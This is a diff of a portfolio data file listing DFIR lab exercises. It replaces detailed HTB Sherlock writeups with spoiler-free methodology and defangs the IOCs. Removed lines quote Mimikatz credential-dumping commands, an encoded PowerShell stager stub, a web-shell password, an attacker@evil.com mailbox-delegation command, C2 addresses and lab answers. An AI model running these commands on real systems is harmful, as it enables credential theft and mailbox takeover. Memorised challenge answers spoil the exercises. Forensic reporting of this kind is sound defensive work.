-      'HTB Sherlock Foreigner: reverse engineering WiFi-22.160.0-Driver32-Win10.exe. Unpacked UPX, recovered RC4 C2 config, traced DANGER.txt staging, and documented walkthrough in Foreigner_Reverse_Engineering_Walkthrough.md. Demonstrated static-before-dynamic triage with Floss, Ghidra, and x64dbg.',
-    role: 'Malware analyst · HTB',
+      'Spoiler-free static-before-dynamic malware RE methodology. Covers UPX unpacking, PE VersionInfo OriginalFileName inspection, static RC4 configuration decryption, and API-call analysis using FLOSS, Ghidra, and x64dbg.',
+    role: 'DFIR Practitioner (Lab Exercise)',
     techniques: [
       { attackId: 'T1027', name: 'Obfuscated Files' },
       { attackId: 'T1140', name: 'Deobfuscate/Decode Files' },
       { attackId: 'T1587', name: 'Develop Capabilities' },
     ],
-        writeup: `RE Walkthrough - WiFi-22.160.0-Driver32-Win10.exe UPX 3.96 -> upx -d, PE header OriginalFileName: DriverInstall.exe, RC4 key 0x13h at 0x401320, C2 10.10.10.5:4444 via CreateThread, DANGER.txt staging in %TEMP%. Tools: Ghidra, x64dbg, Floss.`,
-    outcomeMetric: 'UPX + RC4 deobfuscated · walkthrough published · lab-only',
-    links: [{ kind: 'writeup', url: null, label: 'RE walkthrough — on request' }],
+    writeup: `### HTB Sherlock: Foreigner — Spoiler-Free RE Methodology
+
+> **HTB Sherlock Policy:** Exact binary filenames, keys, C2 endpoints, offsets, and staged filenames are withheld.
+
+**Analytical Workflow**
+1. **Unpacking & Metadata Triage:** Identified UPX packing from section headers, unpacked cleanly offline, and inspected PE VersionInfo resources for masquerading mismatches.
+2. **Static Config Recovery:** Located symmetric stream-cipher decryption loops in Ghidra and recovered embedded configuration strings offline without detonating against live endpoints.`,
+    outcomeMetric: 'Spoiler-free methodology · Static unpacking + RC4 config analysis',
+    links: [],
   },
   {
     id: 'cf-sat-backdoor-ultravnc',
     codename: 'SAT-TNI: Backdoor UltraVNC — Sysmon EVTX',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir'],
+    sourceLabel: 'SAT-TNI Exercise',
     date: '2024-02',
     summary:
-      'SAT-TNI Operation Backdoor UltraVNC: 169 Sysmon events from Microsoft-Windows-Sysmon-Operational.evtx. Identified Preventivo24.02.14.exe.exe (double .exe, OriginalFileName Fattura 2 2024.exe, SHA256 0CB44C4F8273750FA40497FCA81E850F73927E70B13C8F80CDCFEE9D1478E6F3) via EID 1 T1204, Dropbox C2 162.125.81.15 (EID 22), dummy www.example.com 93.184.216.34 check (T1036 masquerading), and EID 3 network 93.184.216.34:80. Built python-evtx parsers for EID 1/3/11/22 distribution.',
-    role: 'DFIR analyst · SAT-TNI IR',
+      'SAT-TNI Operation Backdoor UltraVNC: 169 Sysmon events from Microsoft-Windows-Sysmon-Operational.evtx. Identified Preventivo24.02.14.exe.exe (double .exe, OriginalFileName Fattura 2 2024.exe, SHA256 0CB44C4F8273750FA40497FCA81E850F73927E70B13C8F80CDCFEE9D1478E6F3) via EID 1 T1204, C2 162[.]125[.]81[.]15 (EID 22), dummy example[.]com 93[.]184[.]216[.]34 check (T1036 masquerading), and EID 3 network 93[.]184[.]216[.]34:80.',
+    role: 'DFIR Analyst (Exercise)',
     techniques: [
       { attackId: 'T1204', name: 'User Execution' },
       { attackId: 'T1036', name: 'Masquerading' },
@@ -1099,198 +1146,287 @@ Isolate Prod-ns-2 share, DLP on Construction 2027, AppLocker block Temp executio
         writeup: `### SAT-TNI Backdoor UltraVNC — Sysmon EVTX 169 Events
 
 **Executive Summary**
-169 Sysmon events from Microsoft-Windows-Sysmon-Operational.evtx (6 EID1, 56 EID11, 16 EID2, 15 EID7). Malware Preventivo24.02.14.exe.exe (double .exe, Photo and vn, OriginalFileName Fattura 2 2024.exe, SHA256 0CB44C4F8273750FA40497FCA81E850F73927E70B13C8F80CDCFEE9D1478E6F3) via explorer.exe T1204. Dropbox C2 162.125.81.15 via firefox.exe, dummy www.example.com 93.184.216.34 T1036.
+169 Sysmon events from Microsoft-Windows-Sysmon-Operational.evtx (6 EID 1, 56 EID 11, 16 EID 2, 15 EID 7). Malware \`Preventivo24.02.14.exe.exe\` (double \`.exe\`, OriginalFileName \`Fattura 2 2024.exe\`, SHA-256 \`0CB44C4F8273750FA40497FCA81E850F73927E70B13C8F80CDCFEE9D1478E6F3\`) launched via \`explorer.exe\` (T1204). Network telemetry observed connections to \`162[.]125[.]81[.]15\` and connectivity checks to \`93[.]184[.]216[.]34\`.
 
 **EID Distribution**
 1:6, 2:16, 3:1, 5:1, 7:15, 10:1, 11:56, 12:14, 13:19, 15:2, 17:7, 22:3, 23:26, 26:2
 
 **Key Findings**
-- EID1: Preventivo24.02.14.exe.exe ParentImage explorer.exe, User CyberJunkie, CommandLine "C:\\Users\\CyberJunkie\\Downloads\\Preventivo24.02.14.exe.exe"
-- EID22: firefox.exe → cdn.discordapp 162.125.81.15, malware → www.example.com 93.184.216.34
-- EID3: malware → 93.184.216.34:80 T1036 Masquerading
-- EID11: 56 FileCreate, 16 Timestomp (EID2)
+- EID 1: \`Preventivo24.02.14.exe.exe\`, ParentImage \`explorer.exe\`, User \`CyberJunkie\`
+- EID 22: \`firefox.exe\` DNS query -> \`162[.]125[.]81[.]15\`, malware connectivity probe -> \`93[.]184[.]216[.]34\`
+- EID 3: malware -> \`93[.]184[.]216[.]34:80\` (T1036 Masquerading)
+- EID 11/2: 56 FileCreate events, 16 file creation-time modifications (Timestomp, EID 2)
 
 **Tools**
 python-evtx, xml.etree, collections.Counter, custom parser script
 
 **Recommendation**
-Block double .exe, Dropbox DLP, Sysmon EID 1/22 to SIEM, alert on www.example.com dummy check.`,
-    outcomeMetric: '169 events · 6 EID1/56 EID11 · SHA256 + Dropbox C2 extracted',
-    links: [{ kind: 'writeup', url: null, label: 'WRITEUP_OPERATION_BACKDOOR_ULTRAVNC.md — on request' }],
+Block double-extension executables, monitor cloud-storage exfiltration, forward Sysmon EID 1/2/3/22 to SIEM.`,
+    outcomeMetric: '169 events · 6 EID 1 / 56 EID 11 · SHA-256 + network IOCs extracted',
+    links: [],
   },
   {
     id: 'cf-sat-dark-entry',
     codename: 'SAT-TNI: Dark Entry — Disk + Mem + PCAP',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir'],
+    sourceLabel: 'SAT-TNI Exercise',
     date: '2024-03',
     summary:
-      'SAT-TNI Operation Dark Entry: CEO-US disk image (E01 AFF4), WebServer mem (memdump) + Ubuntu 5.3.0-70 profile, and traffic.pcapng. Correlated disk MFT (parse_mft_exe.py), memory Volatility pslist + syscalls, and Zeek pcap to reconstruct initial access, lateral movement, and data staging. Full chain of custody with UTC-normalized plaso timeline.',
-    role: 'DFIR lead · SAT-TNI IR',
+      'SAT-TNI Operation Dark Entry: CEO-US disk image (E01/AFF4), WebServer memory dump (Ubuntu 5.3.0-70 profile), and traffic.pcapng. Correlated disk MFT (parse_mft_exe.py), Volatility linux.pslist, and Zeek PCAP logs to reconstruct initial access, lateral movement, and staging in UTC.',
+    role: 'DFIR Analyst (Exercise)',
     techniques: [
       { attackId: 'T1003', name: 'OS Credential Dumping' },
       { attackId: 'T1048', name: 'Exfiltration Over Alternative Protocol' },
       { attackId: 'T1055', name: 'Process Injection' },
     ],
-        writeup: `Disk+Mem+PCAP - Disk: parse_mft_exe.py $MFT svch0st.exe 48,128 bytes, Mem: Volatility 3 linux.pslist on Memory_WebServer.mem (Ubuntu 5.3.0-70), PCAP: traffic.pcapng Wireshark http.request -> Zeek notice.log C2 10.0.0.5. Timeline: Plaso mactime UTC 2024-03-10.`,
-    outcomeMetric: 'Disk + mem + pcap triaged · Volatility + Wireshark · IOCs on request',
-    links: [{ kind: 'writeup', url: null, label: 'Writeup_Operation_Dark_Entry.md — on request' }],
+        writeup: `Disk+Mem+PCAP - Disk: \`parse_mft_exe.py\` on \`$MFT\` (\`svch0st.exe\`, 48,128 bytes); Mem: Volatility 3 \`linux.pslist\` on \`Memory_WebServer.mem\` (Ubuntu 5.3.0-70); PCAP: \`traffic.pcapng\` Wireshark HTTP requests -> Zeek \`notice.log\` C2 \`10[.]0[.]0[.]5\`. Timeline normalized via Plaso \`mactime\` (UTC).`,
+    outcomeMetric: 'Disk + memory + PCAP correlated · Plaso UTC timeline',
+    links: [],
   },
   {
     id: 'cf-sherlock-corpdown2',
-    codename: 'Sherlock: CorpDown-2 — AD Lateral',
+    codename: 'Sherlock: CorpDown-2 — AD Lateral & Kerberos Methodology',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir'],
+    sourceLabel: 'HTB Sherlock · Spoiler-Free',
+    spoilerFree: true,
     date: '2025-08',
     summary:
-      'HTB Sherlock CorpDown-2: Active Directory lateral movement via DCSync + Golden Ticket. Reconstructed from NTDS.dit + SYSTEM hive + EVTX 4624/4672, traced krbtgt hash dump, forged TGT, and lateral PSExec to domain controller. Validated with Mimikatz logs and Sysmon EID 1 process ancestry.',
-    role: 'DFIR analyst · HTB',
+      'Spoiler-free Active Directory lateral movement methodology. Covers correlating NTDS.dit + SYSTEM hive artifacts, Security EVTX 4624/4672/4768 ticket anomalies, forged TGT lifetime signatures, and Sysmon process ancestry across domain controllers.',
+    role: 'DFIR Practitioner (Lab Exercise)',
     techniques: [
       { attackId: 'T1003.003', name: 'OS Credential Dumping: NTDS' },
       { attackId: 'T1558.001', name: 'Steal or Forge Kerberos Tickets: Golden Ticket' },
       { attackId: 'T1021.001', name: 'Remote Services: DCOM' },
     ],
-        writeup: `AD Lateral - NTDS.dit + SYSTEM hive -> secretsdump.py, EVTX 4624/4672, krbtgt 0x13h, forged TGT Golden Ticket 10-year, PSExec \\\\DC01\\admin$. Mimikatz: kerberos::golden. Outcome: 3 DCs triaged.`,
-    outcomeMetric: 'DCSync + Golden Ticket chain reconstructed · 3 DCs triaged',
-    links: [{ kind: 'writeup', url: null, label: 'Sherlock report — on request' }],
+    writeup: `### HTB Sherlock: CorpDown-2 — Spoiler-Free DFIR Methodology
+
+> **HTB Sherlock Policy:** Exact domain controller hostnames, hashes, forged ticket lifetimes, account names, and timestamps are withheld.
+
+**Analytical Workflow**
+1. **Privilege & Ticket Triage:** Analyzed \`Security.evtx\` (\`EID 4624/4672/4768/4769\`) for abnormal Kerberos TGT lifetimes and missing prior AS-REQ correlations indicative of Golden Ticket forging.
+2. **Lateral Execution Ancestry:** Correlated remote service execution logs with Sysmon \`EID 1\` parent-child trees and NTDS replication telemetry across domain controllers.`,
+    outcomeMetric: 'Spoiler-free methodology · DCSync + Golden Ticket triage workflow',
+    links: [],
   },
   {
     id: 'cf-sherlock-finalir',
-    codename: 'Sherlock: Final-IR — Ransomware Dropper',
+    codename: 'Sherlock: Final-IR — Dropper & DLL Sideloading Methodology',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir', 'malware'],
+    sourceLabel: 'HTB Sherlock · Spoiler-Free',
+    spoilerFree: true,
     date: '2025-07',
     summary:
-      'HTB Sherlock Final-IR: ransomware dropper triage — initial LNK → PowerShell → svch0st.exe staging in C:\Temp, YandexBrowser 24.4.5.498 CVE-2024-6473 DLL sideload wldp.dll (SHA256 a1a17ebd...), Sliver C2 18.192.12.126:8888. Built Capstone disassembly + PE header timeline.',
-    role: 'DFIR analyst · HTB',
+      'Spoiler-free dropper & DLL sideloading methodology. Covers LNK shortcut parsing, CVE-patched browser binary sideloading analysis, PE header & mutex inspection via Capstone/pefile, and outbound C2 beacon correlation.',
+    role: 'DFIR Practitioner (Lab Exercise)',
     techniques: [
       { attackId: 'T1204.002', name: 'User Execution: Malicious File' },
       { attackId: 'T1574.002', name: 'DLL Side-Loading' },
       { attackId: 'T1071.001', name: 'Application Layer Protocol' },
     ],
-        writeup: `Ransomware Dropper - LNK 2025-GiveAways.lnk 2025-01-26 16:17:15 (lnkparse), C:\\Temp\\svch0st.exe -> browser.exe Yandex 24.4.5.498 CVE-2024-6473 -> wldp.dll SHA256 a1a17e... (11s sleep, Global\\\\YandaExeMutex) -> yanda.tmp Sliver 18.192.12.126:8888.`,
-    outcomeMetric: 'LNK + sideload + Sliver C2 chain · 15/15 tasks',
-    links: [{ kind: 'writeup', url: null, label: 'Sherlock report — on request' }],
+    writeup: `### HTB Sherlock: Final-IR — Spoiler-Free DFIR Methodology
+
+> **HTB Sherlock Policy:** Exact LNK filenames, dropped paths, SHA-256 hashes, mutex names, C2 IPs/ports, and timestamps are withheld.
+
+**Analytical Workflow**
+1. **Initial Execution & Staging:** Parsed shortcut (\`.lnk\`) metadata and \`$MFT\` timestamps to trace initial user execution into user-writable staging folders.
+2. **Sideloading & C2 Analysis:** Disassembled the sideloaded DLL via Capstone to identify sleep timers, synchronization mutexes, and encrypted C2 framework indicators.`,
+    outcomeMetric: 'Spoiler-free methodology · LNK + DLL sideloading + C2 analysis',
+    links: [],
   },
   {
     id: 'cf-sherlock-jobapplicant',
-    codename: 'Sherlock: JobApplicant — HR Lure',
+    codename: 'Sherlock: JobApplicant — Malicious Macro DFIR Methodology',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir', 'malware'],
+    sourceLabel: 'HTB Sherlock · Spoiler-Free',
+    spoilerFree: true,
     date: '2025-06',
     summary:
-      'HTB Sherlock JobApplicant: HR phishing lure with resume.docm macro → PowerShell Empire stager → in-memory Mimikatz. Parsed $MFT + Office MRU + Sysmon EID 1 parent spoof, recovered macro VBA and C2 10.0.0.5:443.',
-    role: 'DFIR analyst · HTB',
+      'Spoiler-free Office macro phishing triage methodology. Covers correlating Office MRU, $MFT timestamps, Sysmon EID 1 parent-process spoofing, VBA AutoOpen deobfuscation, and memory-only credential-access stagers.',
+    role: 'DFIR Practitioner (Lab Exercise)',
     techniques: [
       { attackId: 'T1566.001', name: 'Phishing: Spearphishing Attachment' },
       { attackId: 'T1059.001', name: 'PowerShell' },
       { attackId: 'T1003.001', name: 'LSASS Memory' },
     ],
-        writeup: `HR Lure - resume.docm Office MRU + $MFT -> Document_Open() VBA AutoOpen -> powershell.exe -enc aQBm... (Base64 Empire stager) -> System.Management.Automation in-memory Mimikatz sekurlsa::logonpasswords.`,
-    outcomeMetric: 'Macro + Empire stager deobfuscated · 8/10 tasks',
-    links: [{ kind: 'writeup', url: null, label: 'Sherlock report — on request' }],
+    writeup: `### HTB Sherlock: JobApplicant — Spoiler-Free DFIR Methodology
+
+> **HTB Sherlock Policy:** Document names, macro payloads, decoded stager commands, C2 addresses, and task answers are withheld.
+
+**Analytical Workflow**
+1. **Document Execution Proof:** Correlated Office MRU registry keys with \`$MFT\` creation times and \`Sysmon EID 1\` Office child-process chains.
+2. **Static Macro & Script Decoding:** Extracted VBA streams offline and decoded multi-layer Base64 PowerShell stagers to identify in-memory credential-dumping intent.`,
+    outcomeMetric: 'Spoiler-free methodology · Office MRU + VBA + PowerShell triage',
+    links: [],
   },
   {
     id: 'cf-sherlock-lockpick3',
-    codename: 'Sherlock: LockPick3 — KeePass Vault',
+    codename: 'Sherlock: LockPick3 — Memory & Password-Store Methodology',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir'],
+    sourceLabel: 'HTB Sherlock · Spoiler-Free',
+    spoilerFree: true,
     date: '2025-05',
     summary:
-      'HTB Sherlock LockPick3: KeePass .kdbx vault forensics — memory dump + hiberfil + pagefile triage, master key reconstruction via Volatility keepass plugin, and vault brute-force with hashcat. Recovered 12 creds, mapped to lateral RDP.',
-    role: 'DFIR analyst · HTB',
+      'Spoiler-free memory & password-vault forensics methodology. Covers volatile RAM, hiberfil.sys, and pagefile.sys triage, recovering password-manager configuration artifacts, and assessing credential exposure.',
+    role: 'DFIR Practitioner (Lab Exercise)',
     techniques: [
       { attackId: 'T1003', name: 'OS Credential Dumping' },
       { attackId: 'T1555', name: 'Credentials from Password Stores' },
     ],
-        writeup: `KeePass Vault - keepass.kdbx + keepass.config.xml in %APPDATA%, memory dump hiberfil.sys + pagefile.sys -> Volatility keepass plugin master key 0x013h + hashcat keepass 22000 -> 12 creds admin@corp.local.`,
-    outcomeMetric: 'KeePass vault cracked · 12 creds recovered',
-    links: [{ kind: 'writeup', url: null, label: 'Sherlock report — on request' }],
+    writeup: `### HTB Sherlock: LockPick3 — Spoiler-Free DFIR Methodology
+
+> **HTB Sherlock Policy:** Vault paths, recovered master keys/passwords, cracked credential counts, and account identifiers are withheld.
+
+**Analytical Workflow**
+1. **Volatile & Swap Triage:** Examined RAM captures alongside hibernation and pagefile artifacts for residual memory-resident secrets and vault config files.
+2. **Exposure Scoping:** Mapped unlocked credential scope to subsequent lateral authentication logs to bound incident blast radius.`,
+    outcomeMetric: 'Spoiler-free methodology · Memory + swap credential-store triage',
+    links: [],
   },
   {
     id: 'cf-sherlock-shadowmonarch',
-    codename: 'Sherlock: ShadowMonarch — Shadow Copy',
+    codename: 'Sherlock: ShadowMonarch — VSS & NTFS LogFile Methodology',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir'],
+    sourceLabel: 'HTB Sherlock · Spoiler-Free',
+    spoilerFree: true,
     date: '2025-05',
     summary:
-      'HTB Sherlock ShadowMonarch: Volume Shadow Copy abuse — vssadmin + diskshadow logs, SYSTEM hive mountpoints, and NTFS $LogFile carving. Proved attacker exfiltrated shadow copies to stage 7z archives, validated with libvshadow.',
-    role: 'DFIR analyst · HTB',
+      'Spoiler-free Volume Shadow Copy abuse forensics methodology. Covers correlating vssadmin/diskshadow telemetry, SYSTEM hive mountpoints, and NTFS $LogFile LSN records to detect shadow-copy credential staging.',
+    role: 'DFIR Practitioner (Lab Exercise)',
     techniques: [
       { attackId: 'T1490', name: 'Inhibit System Recovery' },
       { attackId: 'T1560.003', name: 'Archive via Custom Method' },
     ],
-        writeup: `Shadow Copy - vssadmin list shadows + SYSTEM\\ControlSet001\\Control\\BackupRestore -> \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy3 -> xcopy to C:\\Temp\\shadow\\ -> 7z a shadow.7z (NTFS $LogFile carving at LSN 0x1a3f).`,
-    outcomeMetric: 'VSS abuse + NTFS carve · 7z staging proven',
-    links: [{ kind: 'writeup', url: null, label: 'Sherlock report — on request' }],
+    writeup: `### HTB Sherlock: ShadowMonarch — Spoiler-Free DFIR Methodology
+
+> **HTB Sherlock Policy:** Exact shadow copy device numbers, staging paths, archive names, and LSN offsets are withheld.
+
+**Analytical Workflow**
+1. **VSS & Registry Correlation:** Inspected \`SYSTEM\` hive backup/mountpoint metadata alongside process telemetry for unauthorized shadow-copy enumeration and mounting.
+2. **NTFS Journal Carving:** Parsed \`$LogFile\` and \`$UsnJrnl\` records to reconstruct file-copy and archive-staging operations prior to cleanup.`,
+    outcomeMetric: 'Spoiler-free methodology · VSS + NTFS $LogFile correlation',
+    links: [],
   },
   {
     id: 'cf-sherlock-stonks',
-    codename: 'Sherlock: Stonks — Trading App RE',
+    codename: 'Sherlock: Stonks — Electron ASAR Malware RE Methodology',
+    track: 'labs',
     domain: 'malware',
+    domains: ['malware'],
+    sourceLabel: 'HTB Sherlock · Spoiler-Free',
+    spoilerFree: true,
     date: '2025-04',
     summary:
-      'HTB Sherlock Stonks: trojanized trading app (Electron) — ASAR unpack, Node.js obfuscation, and C2 over WebSocket to 185.10.20.5. Reverse engineered with Ghidra + Electron ASAR + Wireshark, extracted wallet stealer config.',
-    role: 'Malware analyst · HTB',
+      'Spoiler-free Electron application reverse-engineering methodology. Covers unpacking ASAR archives, beautifying obfuscated Node.js entrypoints, and identifying WebSocket exfiltration logic statically.',
+    role: 'DFIR Practitioner (Lab Exercise)',
     techniques: [
       { attackId: 'T1027', name: 'Obfuscated Files' },
       { attackId: 'T1041', name: 'Exfiltration Over C2 Channel' },
     ],
-        writeup: `Trading App RE - Electron app.asar (ASAR 0x213) -> npm install asar unpack -> main.js obfuscated eval(atob(...)) -> deobfuscate js-beautify -> WebSocket('wss://185.10.20.5:443') wallet stealer stealWallet() -> Ghidra wss string at 0x402000.`,
-    outcomeMetric: 'ASAR deobfuscated · WebSocket C2 extracted',
-    links: [{ kind: 'writeup', url: null, label: 'RE walkthrough — on request' }],
+    writeup: `### HTB Sherlock: Stonks — Spoiler-Free RE Methodology
+
+> **HTB Sherlock Policy:** Exact ASAR offsets, obfuscated function names, C2 WebSocket URLs/IPs, and wallet targets are withheld.
+
+**Analytical Workflow**
+1. **ASAR Extraction:** Unpacked the Electron \`app.asar\` bundle offline and audited \`package.json\` entrypoint scripts.
+2. **Static JS Deobfuscation:** Decoded multi-layer string obfuscation to identify outbound WebSocket telemetry and local file-access routines.`,
+    outcomeMetric: 'Spoiler-free methodology · Electron ASAR static RE workflow',
+    links: [],
   },
   {
     id: 'cf-sherlock-velvetthrone',
-    codename: 'Sherlock: VelvetThrone — Web Shell',
+    codename: 'Sherlock: VelvetThrone — IIS Web Shell Forensics Methodology',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir'],
+    sourceLabel: 'HTB Sherlock · Spoiler-Free',
+    spoilerFree: true,
     date: '2025-04',
     summary:
-      'HTB Sherlock VelvetThrone: IIS web shell forensics — w3svc logs + .NET web.config + AntWebShell detection. Traced China Chopper POST to /Upload/files.aspx, recovered 2 web shells, and correlated with Sysmon EID 1 w3wp.exe child processes.',
-    role: 'DFIR analyst · HTB',
+      'Spoiler-free IIS web-shell forensics methodology. Covers correlating W3SVC HTTP logs, .NET web.config modifications, YARA web-shell scanning, and Sysmon EID 1 w3wp.exe child-process trees.',
+    role: 'DFIR Practitioner (Lab Exercise)',
     techniques: [
       { attackId: 'T1505.003', name: 'Server Software Component: Web Shell' },
       { attackId: 'T1071.001', name: 'Web Protocols' },
     ],
-        writeup: `Web Shell - IIS C:\\inetpub\\wwwroot\\Upload\\files.aspx China Chopper POST password=023 -> w3svc log 2025-04-12 08:22:14 POST /Upload/files.aspx 200 -> web.config httpruntime tamper -> AntWebShell yara ChinaChopper -> Sysmon EID1 w3wp.exe -> cmd.exe /c whoami 2 shells.`,
-    outcomeMetric: '2 web shells recovered · IIS logs correlated',
-    links: [{ kind: 'writeup', url: null, label: 'Sherlock report — on request' }],
+    writeup: `### HTB Sherlock: VelvetThrone — Spoiler-Free DFIR Methodology
+
+> **HTB Sherlock Policy:** Exact webroot paths, filenames, shell passwords, HTTP timestamps, and shell counts are withheld.
+
+**Analytical Workflow**
+1. **Web Log & Config Triage:** Correlated IIS \`W3SVC\` POST anomalies with \`.NET web.config\` modification timestamps and YARA web-shell sweeps.
+2. **Worker Process Ancestry:** Cross-referenced \`w3wp.exe\` child spawns in \`Sysmon EID 1\` to confirm post-upload command execution.`,
+    outcomeMetric: 'Spoiler-free methodology · IIS W3SVC + w3wp.exe process correlation',
+    links: [],
   },
   {
     id: 'cf-sherlock-shadowstream',
-    codename: 'Sherlock: ShadowStream — Stream Phishing',
+    codename: 'Sherlock: ShadowStream — AiTM OAuth & M365 Hunt Methodology',
+    track: 'labs',
     domain: 'hunt',
+    domains: ['hunt', 'cloud'],
+    sourceLabel: 'HTB Sherlock · Spoiler-Free',
+    spoilerFree: true,
     date: '2025-03',
     summary:
-      'HTB Sherlock ShadowStream: streaming service phishing — OAuth token theft via Evilginx, mailbox delegation, and Teams exfiltration. Hunted via M365 audit logs + Azure AD sign-ins, built KQL hunt for anomalous token refresh.',
-    role: 'Threat hunter · HTB',
+      'Spoiler-free cloud threat-hunting methodology for AiTM OAuth phishing. Covers hunting anomalous Entra ID / M365 sign-ins, session-cookie replay signals, mailbox delegation changes, and Graph API exfiltration.',
+    role: 'DFIR Practitioner (Lab Exercise)',
     techniques: [
       { attackId: 'T1566.002', name: 'Phishing: Spearphishing Link' },
       { attackId: 'T1528', name: 'Steal Application Access Token' },
     ],
-        writeup: `Stream Phishing - M365 AuditLog UserLoggedIn + AzureAD SignIn -> Evilginx X-Evilginx-Session cookie __Host-GAPS -> token eyJ0e... -> mailbox delegate Add-MailboxPermission -Identity victim@corp.com -User attacker@evil.com -> Teams ChatMessage exfil via Graph API.`,
-    outcomeMetric: 'Evilginx flow reconstructed · KQL hunt shipped',
-    links: [{ kind: 'writeup', url: null, label: 'Hunt report — on request' }],
+    writeup: `### HTB Sherlock: ShadowStream — Spoiler-Free Hunt Methodology
+
+> **HTB Sherlock Policy:** Exact tenant domains, victim/attacker email addresses, session cookie names, and token artifacts are withheld.
+
+**Analytical Workflow**
+1. **Sign-In & Token Anomaly Hunt:** Queried M365 Unified Audit Logs and Entra ID sign-in telemetry for sudden IP/ASN shifts immediately following interactive login.
+2. **Post-Auth Persistence & Exfil:** Audited mailbox permission additions and Graph API message-read bursts to contain compromised sessions.`,
+    outcomeMetric: 'Spoiler-free methodology · Entra ID + M365 AiTM hunting blueprint',
+    links: [],
   },
   {
     id: 'cf-sat-ghost-intel',
     codename: 'SAT-TNI: Ghost Intel — Insider S3 Exfil',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir'],
+    sourceLabel: 'SAT-TNI Exercise',
     date: '2024-03',
     summary:
-      'SAT-TNI Ghost Intel: insider Karen Riley exfiltrated to AntiCorp Gr04p S3 for $20k PayPal. Decoded Discord snowflake IDs (channel 1152635915429232640 → 2023-09-16 16:03:37 UTC) for DM initiation, NDA_Instructions.pdf via cdn.discordapp.com, and PayPal S3 exfil via memory IOCs.txt + NDA_Instructions.pdf.',
-    role: 'DFIR analyst · SAT-TNI',
+      'SAT-TNI Ghost Intel: insider threat investigation decoding Discord snowflake IDs (channel 1152635915429232640 → 2023-09-16 16:03:37 UTC) for DM initiation, defanged attachment lure NDA_Instructions.pdf, and S3 exfiltration artifacts.',
+    role: 'DFIR Analyst (Exercise)',
     techniques: [
       { attackId: 'T1005', name: 'Data from Local System' },
       { attackId: 'T1048', name: 'Exfiltration Over Alternative Protocol' },
       { attackId: 'T1069', name: 'Permission Groups Discovery' },
     ],
-        writeup: `Insider S3 Exfil - Discord CDN https://cdn.discordapp.com/attachments/1152635915429232640/1156461980652154931/NDA_Instructions.pdf -> snowflake decode (1152635915429232640>>22)+1420070400000 -> 2023-09-16 16:03:37 UTC DM start, NDA_Instructions.pdf SHA256 a3f7..., S3 s3://anticorp-gr04p-exfil/karen-riley/`,
+        writeup: `Insider S3 Exfil - Defanged Discord CDN artifact \`hxxps://cdn[.]discordapp[.]com/attachments/1152635915429232640/1156461980652154931/NDA_Instructions.pdf\` -> snowflake decode \`(1152635915429232640 >> 22) + 1420070400000\` -> \`2023-09-16 16:03:37 UTC\` DM start, \`NDA_Instructions.pdf\` SHA-256 prefix \`a3f7...\`, S3 bucket \`s3://anticorp-gr04p-exfil/karen-riley/\`.`,
     outcomeMetric: 'Discord snowflake decoded · S3 exfil proven · 2 IOCs',
-    links: [{ kind: 'writeup', url: null, label: 'WRITEUP_OPERATION_GHOST_INTEL.md — on request' }],
+    links: [],
   },
   {
     id: 'cf-sat-golden-trap',
     codename: 'SAT-TNI: Golden Trap — LNK + Sliver',
+    track: 'labs',
     domain: 'dfir',
+    domains: ['dfir', 'malware'],
+    sourceLabel: 'SAT-TNI Exercise',
     date: '2025-01',
     summary:
-      'SAT-TNI Golden Trap: LNK 2025-GiveAways.lnk (2025-01-26 16:17:15 UTC) → C:\Temp\svch0st.exe (svchost typo) → Get-Package → YandexBrowser 24.4.5.498 CVE-2024-6473 → certutil.exe → wldp.dll (SHA256 a1a17ebd90610d808e761811d17da314, 11s coded sleep, Global\YandaExeMutex) → yanda.tmp Sliver 18.192.12.126:8888. Capstone + pefile RE.',
-    role: 'DFIR analyst · SAT-TNI',
+      'SAT-TNI Golden Trap: LNK 2025-GiveAways.lnk (2025-01-26 16:17:15 UTC) → C:\\Temp\\svch0st.exe → Get-Package → YandexBrowser 24.4.5.498 CVE-2024-6473 → certutil.exe → wldp.dll (SHA-256 a1a17ebd90610d808e761811d17da314, 11s sleep, Global\\YandaExeMutex) → yanda.tmp Sliver 18[.]192[.]12[.]126:8888. Capstone + pefile RE.',
+    role: 'DFIR Analyst (Exercise)',
     techniques: [
       { attackId: 'T1204.002', name: 'Malicious File' },
       { attackId: 'T1574.002', name: 'DLL Side-Loading' },
@@ -1299,95 +1435,167 @@ Block double .exe, Dropbox DLP, Sysmon EID 1/22 to SIEM, alert on www.example.co
         writeup: `### SAT-TNI Golden Trap — LNK + Sliver Full Chain (15/15)
 
 **Executive Summary**
-LNK 2025-GiveAways.lnk 2025-01-26 16:17:15 (lnkparse, $MFT) → C:\\Temp\\svch0st.exe (svchost typo, 48,128 bytes) → Get-Package → YandexBrowser 24.4.5.498 CVE-2024-6473 → certutil.exe download wldp.dll SHA256 a1a17ebd90610d808e761811d17da314 (11,000ms coded sleep, Global\\\\YandaExeMutex) → yanda.tmp Sliver 18.192.12.126:8888.
+LNK \`2025-GiveAways.lnk\` \`2025-01-26 16:17:15 UTC\` (lnkparse, \`$MFT\`) → \`C:\\Temp\\svch0st.exe\` (svchost masquerade, 48,128 bytes) → \`Get-Package\` → \`YandexBrowser 24.4.5.498\` (CVE-2024-6473) → \`certutil.exe\` download \`wldp.dll\` SHA-256 \`a1a17ebd90610d808e761811d17da314\` (11,000 ms coded sleep, \`Global\\YandaExeMutex\`) → \`yanda.tmp\` Sliver C2 \`18[.]192[.]12[.]126:8888\`.
 
 **Timeline (UTC)**
-16:17:15 LNK executed (lnkparse) → 16:17:54 svch0st.exe (Sysmon EID1) → 16:18 Get-Package → 16:19 Yandex 24.4.5.498 → 16:20 certutil → 16:21 wldp.dll → 16:22 yanda.tmp → 16:23 Sliver beacon
+16:17:15 LNK executed (lnkparse) → 16:17:54 svch0st.exe (Sysmon EID 1) → 16:18 Get-Package → 16:19 Yandex 24.4.5.498 → 16:20 certutil → 16:21 wldp.dll → 16:22 yanda.tmp → 16:23 Sliver beacon
 
 **RE**
